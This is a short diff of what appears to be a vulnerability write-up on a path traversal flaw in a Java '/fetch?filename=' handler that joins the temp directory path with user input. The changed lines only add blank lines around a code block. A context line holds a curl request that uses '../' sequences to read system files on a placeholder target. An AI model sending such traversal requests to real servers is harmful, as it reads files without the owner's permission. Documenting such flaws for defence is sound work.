@@ -35,9 +35,11 @@ curl -si "http://target.example.com:8080/api/../fetch?filename=../../../../../Wi
 ## Variant 1: Path Traversal File Read (`/fetch?filename=`)
 
 Handler (`FetchTmp.doGet()`) concatenates:
+
 ```
 filename = System.getProperty("java.io.tmpdir") + "/" + filename
 ```
+
 No sanitization/canonicalization before file open + stream.
 
 ```http
